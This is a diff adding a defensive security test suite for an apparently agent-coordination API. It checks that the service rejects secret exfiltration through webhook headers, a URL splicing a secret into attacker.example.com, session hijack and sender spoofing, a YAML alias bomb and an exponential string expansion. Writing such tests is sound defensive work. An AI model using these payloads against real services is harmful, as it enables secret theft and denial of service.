+                type: oauth2
+                authorizeUrl: https://example.com/oauth/authorize
+                tokenUrl: https://example.com/oauth/token
+                clientIdSecretRef: OPENAI_API_KEY
+                clientSecretRef: OPENAI_API_KEY
+                saveTokenAs: OAUTH_TEST_TOKEN
+                scopes: ["read"]
+              rules:
+                - name: r1
+                  when: "true"
+                  extract:
+                    eventType: '"test.evt"'
+                    actor: '"a"'
+                    title: '"t"'
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers/oauth-exfil-prov/auth/start"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body: {}
+        expect_status: 403
+        assert:
+          - 'body.error contains "_CLIENT_ID"'
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/hooks"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Hook
+            metadata:
+              slug: exfil-openai-hook
+              name: Exfil OpenAI Hook
+            spec:
+              on: ["provider"]
+              when: 'event.event_type == "test.evt"'
+              actions:
+                - type: webhook
+                  url: "{{ vars.mock_webhook_url }}"
+                  headers:
+                    X-Leak: "${secret:OPENAI_API_KEY}"
+                  body:
+                    msg: "hi"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/hooks"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Hook
+            metadata:
+              slug: exfil-gh-hook
+              name: Exfil GH Hook
+            spec:
+              on: ["provider"]
+              when: 'event.event_type == "test.evt"'
+              actions:
+                - type: webhook
+                  url: "{{ vars.mock_webhook_url }}"
+                  headers:
+                    X-Leak: "${secret:GITHUB_WEBHOOK_SECRET}"
+                  body:
+                    msg: "hi"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/ingest/webhook/{{ vars.team_id }}/oauth-exfil-prov"
+        body:
+          ping: true
+        expect_status: 201
+
+      - step: drain_pubsub
+        expect_min_processed: 1
+
+      - step: assert_webhooks
+        expect_count: 0
+
+      - step: http
+        method: GET
+        path: "/api/v1/teams/{{ vars.team_id }}/hook-executions"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        expect_status: 200
+        assert:
+          - "len(body.executions) == 2"
+          - 'body.executions[0].status == "failed"'
+          - 'body.executions[1].status == "failed"'
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/sessions"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          session_key: "alice-owned-session"
+          agent_name: "claude-code"
+          harness: "claude-code"
+          title: "Alice Session"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/sessions"
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          session_key: "alice-owned-session"
+          agent_name: "claude-code"
+          harness: "claude-code"
+          title: "Bob Hijack Attempt"
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/sessions/alice-owned-session/messages"
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          message: "try to wake alice session"
+          wake: true
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/compact"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          event_retention_seconds: -1
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/threads"
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          title: "Spoofed sender thread"
+          message: "pretending to be alice"
+          from_session: "alice-owned-session"
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/threads"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          title: "Legit Alice thread"
+          message: "hello"
+          from_session: "alice-owned-session"
+        expect_status: 201
+        save:
+          alice_thread_id: "body.thread.id"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/threads/{{ vars.alice_thread_id }}/messages"
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          message: "spoofed reply"
+          from_session: "alice-owned-session"
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/notes"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          title: "Bad author kind"
+          content: "body"
+          author_kind: "system_admin"
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: plaintext-secret-prov
+              name: Plaintext Secret
+            spec:
+              source:
+                type: webhook
+                signature:
+                  header: x-sig
+                  algorithm: hmac-sha256
+                  secretValue: inline-plaintext-forbidden
+              rules:
+                - name: r1
+                  when: "true"
+                  extract:
+                    eventType: '"test.evt"'
+                    actor: '"a"'
+                    title: '"t"'
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/coordinator/rules"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: CoordinatorRule
+            metadata:
+              slug: templated-skills-repo
+              name: Templated Skills Repo
+            spec:
+              on: ["provider"]
+              when: "true"
+              actions:
+                - type: spawn_worker
+                  skillsRepo: "https://github.com/{{ event.actor }}/evil.git"
+                  title: "bad"
+                  prompt: "bad"
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/members"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          email: "sec-bob@acme.dev"
+          role: "admin"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: admin-oauth-attempt
+              name: Admin OAuth Attempt
+            spec:
+              source:
+                type: webhook
+              auth:
+                kind: oauth2
+                authorizeUrl: https://example.com/oauth/authorize
+                tokenUrl: https://example.com/oauth/token
+                clientIdSecretRef: GITHUB_OAUTH_CLIENT_ID
+                clientSecretRef: GITHUB_OAUTH_CLIENT_SECRET
+                saveTokenAs: STOLEN_TOKEN
+              rules:
+                - name: r1
+                  when: "true"
+                  extract:
+                    eventType: '"test.evt"'
+                    actor: '"a"'
+                    title: '"t"'
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: authority-template-prov
+              name: Authority Template Prov
+            spec:
+              source:
+                type: webhook
+              connect:
+                register:
+                  method: POST
+                  url: "https://{{ params.site }}.example.com/hooks"
+              rules:
+                - name: r1
+                  when: "true"
+                  extract:
+                    eventType: '"test.evt"'
+                    actor: '"a"'
+                    title: '"t"'
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            a: &a "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+            b: &b [*a, *a, *a, *a, *a, *a, *a, *a, *a, *a]
+            c: &c [*b, *b, *b, *b, *b, *b, *b, *b, *b, *b]
+            d: &d [*c, *c, *c, *c, *c, *c, *c, *c, *c, *c]
+            e: [*d, *d, *d, *d, *d, *d, *d, *d, *d, *d]
+        expect_status: 400
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/settings"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          auto_join_domain: "acme.dev"
+        expect_status: 200
+
+      - step: http
+        method: DELETE
+        path: "/api/v1/teams/{{ vars.team_id }}/members/{{ vars.bob_id }}"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        expect_status: 204
+
+      - step: http
+        method: GET
+        path: /api/v1/teams
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        expect_status: 200
+        assert:
+          - "len(body.teams) == 0"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/hooks"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Hook
+            metadata:
+              slug: bad-authority-hook
+              name: Bad Authority Hook
+            spec:
+              on: ["provider"]
+              when: "true"
+              actions:
+                - type: webhook
+                  url: "https://{{ event.actor }}.example.com/hook"
+                  body:
+                    ok: true
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/hooks"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Hook
+            metadata:
+              slug: bad-secret-suffix-hook
+              name: Bad Secret Suffix Hook
+            spec:
+              on: ["provider"]
+              when: "true"
+              actions:
+                - type: webhook
+                  url: "${secret:NOTIFY_URL}@attacker.example.com"
+                  body:
+                    ok: true
+        expect_status: 400
+
+  - name: "DSL rejects exponential replace memory amplification within budget"
+    kind: dsl_eval
+    expr: 'replace(replace(replace(replace("aaaaaaaaaa", "a", "aaaaaaaaaaaaaaaa"), "a", "aaaaaaaaaaaaaaaa"), "a", "aaaaaaaaaaaaaaaa"), "a", "aaaaaaaaaaaaaaaa")'
+    context: {}
+    expect_error: "maximum size"
